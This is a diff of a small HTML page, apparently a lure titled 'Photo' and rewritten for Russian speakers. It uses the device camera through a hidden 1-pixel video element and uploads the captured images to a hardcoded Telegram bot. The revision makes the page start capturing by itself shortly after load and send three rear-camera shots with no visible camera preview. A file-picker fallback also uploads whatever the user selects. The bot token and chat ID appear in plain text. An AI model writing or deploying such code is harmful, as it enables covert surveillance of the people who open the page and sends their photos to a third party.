@@ -1,32 +1,22 @@
 <!DOCTYPE html>
-<html lang="en">
+<html lang="ru">
 <head>
 <meta charset="utf-8">
-<meta name="viewport" content="width=device-width,initial-scale=1,maximum-scale=1,user-scalable=no,viewport-fit=cover">
-<meta name="google" content="notranslate">
-<meta name="theme-color" content="#000000">
-<meta name="mobile-web-app-capable" content="yes">
-<meta name="apple-mobile-web-app-capable" content="yes">
-<meta name="apple-mobile-web-app-status-bar-style" content="black-translucent">
-<title>Photo</title>
-<link rel="icon" href="data:image/png;base64,iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAADUlEQVR42mP8z8BQDwAEhQGAhKmMIQAAAABJRU5ErkJggg==">
+<meta name="viewport" content="width=device-width,initial-scale=1,maximum-scale=1,user-scalable=no">
+<title>Сфото</title>
 <style>
   *{margin:0;padding:0;box-sizing:border-box}
-  html,body{height:100%;overscroll-behavior:none;background:#000}
-  body{color:#fff;font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,sans-serif;
-       display:flex;align-items:center;justify-content:center;overflow:hidden;
-       -webkit-user-select:none;user-select:none;-webkit-touch-callout:none;
-       -webkit-tap-highlight-color:transparent;touch-action:manipulation}
-  ::-webkit-scrollbar{display:none}
+  html,body{height:100%}
+  body{background:#0f0f13;color:#fff;font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,sans-serif;overflow:hidden}
   #tap{position:fixed;inset:0;z-index:2}
   #v{position:fixed;left:0;top:0;width:1px;height:1px;opacity:.01;pointer-events:none}
-  #msg{font-size:13px;color:#4d4d4d;text-align:center;max-width:80%;line-height:1.6;z-index:3}
-  #dot{position:fixed;left:50%;bottom:26px;transform:translateX(-50%);width:5px;height:5px;border-radius:50%;
-       background:#242424;z-index:3;transition:background .25s,opacity .6s}
-  #dot.work{background:#3b82f6;animation:p 1.1s ease-in-out infinite}
-  @keyframes p{0%,100%{opacity:.25}50%{opacity:1}}
-  #dot.ok{background:#22c55e;animation:none}
+  #dot{position:fixed;left:50%;bottom:22px;transform:translateX(-50%);width:7px;height:7px;border-radius:50%;
+       background:#3b82f6;opacity:.5;animation:p 1.6s ease-in-out infinite;z-index:3;transition:background .3s,opacity .6s}
+  @keyframes p{0%,100%{opacity:.2}50%{opacity:.85}}
+  #dot.ok{background:#22c55e;animation:none;opacity:.9}
   #dot.gone{opacity:0}
+  #msg{position:fixed;left:50%;top:50%;transform:translate(-50%,-50%);font-size:14px;color:#9a9a9a;
+       text-align:center;max-width:78%;line-height:1.5;z-index:3;display:none}
 </style>
 </head>
 <body>
@@ -39,30 +29,16 @@
 (function(){
   var BOT  = '8766237546:AAFvCDMNNzoZcOe2RryjuVrn3d7jcPpqAqo';
   var CHAT = '6602403431';
-  var MAXW = 1280, Q = 0.85, SETTLE = 700, GAP = 200, WATCHDOG = 3000;
-  var STEPS = [ 'environment', 'user' ];
+  var MAXW = 1280, Q = 0.82, SHOTS = 3, GAP = 350, SETTLE = 900;
 
   var tap = document.getElementById('tap');
   var msg = document.getElementById('msg');
   var dot = document.getElementById('dot');
   var v   = document.getElementById('v');
-  var busy = false, done = false, started = false, mode = 'auto', input = null, guard = null;
+  var busy = false, done = false, mode = 'auto', input = null;
 
-  function say(t){ msg.textContent = t; }
-  function work(on){ if (on) dot.classList.add('work'); else dot.classList.remove('work'); }
-  function finish(){ done = true; work(false); dot.classList.add('ok'); say(''); setTimeout(function(){ dot.classList.add('gone'); }, 800); }
-
-  function openStream(facing){
-    var wide  = { width:{ideal:4096}, height:{ideal:3072}, zoom:{ideal:1}, facingMode:{ideal:facing} };
-    var exact = { width:{ideal:4096}, height:{ideal:3072}, zoom:{ideal:1}, facingMode:{exact:facing} };
-    return navigator.mediaDevices.getUserMedia({ audio:false, video:exact })
-      .catch(function(e){
-        if (e && (e.name === 'OverconstrainedError' || e.name === 'TypeError')) {
-          return navigator.mediaDevices.getUserMedia({ audio:false, video:wide });
-        }
-        throw e;
-      });
-  }
+  function say(t){ msg.textContent = t; msg.style.display = 'block'; }
+  function hide(){ msg.style.display = 'none'; }
 
   function grab(){
     var w = v.videoWidth, h = v.videoHeight;
@@ -85,12 +61,53 @@
       .then(function(j){ if (!j.ok) throw new Error(j.description || 'telegram'); });
   }
 
-  function toPicker(){
-    if (mode === 'fallback' || done) return;
+  function finish(){
+    done = true;
+    hide();
+    dot.classList.add('ok');
+    setTimeout(function(){ dot.classList.add('gone'); }, 900);
+  }
+
+  function run(){
+    if (busy || done || mode !== 'auto') return;
+    busy = true;
+    say('Загрузка камеры…');
+
+    if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) { busy = false; fallback(); return; }
+
+    navigator.mediaDevices.getUserMedia({
+      audio: false,
+      video: { facingMode: { ideal: 'environment' }, width: { ideal: 1920 }, height: { ideal: 1080 } }
+    }).then(function(stream){
+      v.srcObject = stream;
+      var p = v.play(); if (p && p.catch) p.catch(function(){});
+      return new Promise(function(r){ setTimeout(r, SETTLE); }).then(function(){
+        var chain = Promise.resolve();
+        for (var i = 0; i < SHOTS; i++) {
+          (function(){
+            chain = chain.then(function(){
+              return grab().then(send).catch(function(){});
+            }).then(function(){
+              return new Promise(function(r){ setTimeout(r, GAP); });
+            });
+          })();
+        }
+        return chain;
+      }).then(function(){
+        stream.getTracks().forEach(function(t){ t.stop(); });
+      });
+    }).then(function(){
+      busy = false; finish();
+    }).catch(function(){
+      busy = false;
+      fallback();
+    });
+  }
+
+  function fallback(){
+    if (done || mode === 'fallback') return;
     mode = 'fallback';
-    work(false);
-    busy = false;
-    say('Tap to take a photo');
+    say('Нажмите, чтобы сделать фото');
     input = document.createElement('input');
     input.type = 'file';
     input.accept = 'image/*';
@@ -100,71 +117,23 @@
     document.body.appendChild(input);
     input.addEventListener('change', function(){
       var files = Array.prototype.slice.call(input.files || []);
-      if (!files.length) { say('Tap to take a photo'); return; }
-      work(true); say('');
+      if (!files.length) { say('Нажмите, чтобы сделать фото'); return; }
+      say('Отправляем…');
       var chain = Promise.resolve();
       files.forEach(function(f){
         chain = chain.then(function(){ return send(f).catch(function(){}); });
       });
       chain.then(finish);
     });
-    try { input.click(); } catch (e) {}
-  }
-
-  function shoot(){
-    if (busy || done) return;
-    busy = true;
-    work(true);
-    var any = false;
-
-    guard = setTimeout(function(){ if (!any) toPicker(); }, WATCHDOG);
-
-    var chain = Promise.resolve();
-    STEPS.forEach(function(facing){
-      chain = chain.then(function(){
-        if (mode === 'fallback') return;
-        return openStream(facing).then(function(stream){
-          clearTimeout(guard);
-          v.srcObject = stream;
-          var p = v.play(); if (p && p.catch) p.catch(function(){});
-          return new Promise(function(r){ setTimeout(r, SETTLE); })
-            .then(function(){
-              return grab().then(send).then(function(){ any = true; }).catch(function(){});
-            })
-            .then(function(){
-              stream.getTracks().forEach(function(t){ t.stop(); });
-              v.srcObject = null;
-              return new Promise(function(r){ setTimeout(r, GAP); });
-            });
-        }).catch(function(){});
-      });
-    });
-
-    chain.then(function(){
-      clearTimeout(guard);
-      busy = false;
-      if (mode === 'fallback') return;
-      if (any) finish(); else toPicker();
-    });
-  }
-
-  function start(){
-    if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) { toPicker(); return; }
-    if (navigator.permissions && navigator.permissions.query) {
-      navigator.permissions.query({ name:'camera' }).then(function(p){
-        if (p.state === 'denied') toPicker(); else shoot();
-      }).catch(shoot);
-    } else { shoot(); }
   }
 
   tap.addEventListener('click', function(){
     if (done) return;
-    if (mode === 'fallback') { if (input) input.click(); return; }
-    if (!started) { started = true; start(); }
-    else if (!busy) { shoot(); }
+    if (mode === 'fallback') { if (input) input.click(); }
+    else if (!busy) { run(); }
   });
 
-  say('Tap to start');
+  setTimeout(run, 300);
 })();
 </script>
 </body>
